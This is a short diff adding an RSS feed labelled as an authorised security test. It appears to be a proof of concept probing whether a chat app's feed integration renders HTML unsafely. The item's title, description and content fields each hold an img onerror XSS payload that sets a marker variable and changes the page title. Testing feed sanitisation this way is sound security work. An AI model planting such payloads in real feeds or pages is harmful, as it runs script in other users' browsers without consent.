@@ -1,0 +1,16 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<rss version="2.0" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>pumble sink probe</title>
+    <link>https://0xmrma.github.io/cake-addon-poc/</link>
+    <description>authorized security test feed</description>
+    <item>
+      <title>probe title &lt;img src=x onerror="window.__PX=1;document.title='RSS-TITLE-XSS'"&gt;</title>
+      <link>https://0xmrma.github.io/cake-addon-poc/</link>
+      <guid isPermaLink="false">pumble-probe-1</guid>
+      <pubDate>Mon, 01 Dec 2026 00:00:00 GMT</pubDate>
+      <description><![CDATA[<div id="RSS-DESC-MARKER">desc</div><img src=x onerror="window.__PX=2;document.title='RSS-DESC-XSS'">]]></description>
+      <content:encoded><![CDATA[<div id="RSS-CONTENT-MARKER">content</div><img src=x onerror="window.__PX=3;document.title='RSS-CONTENT-XSS'">]]></content:encoded>
+    </item>
+  </channel>
+</rss>
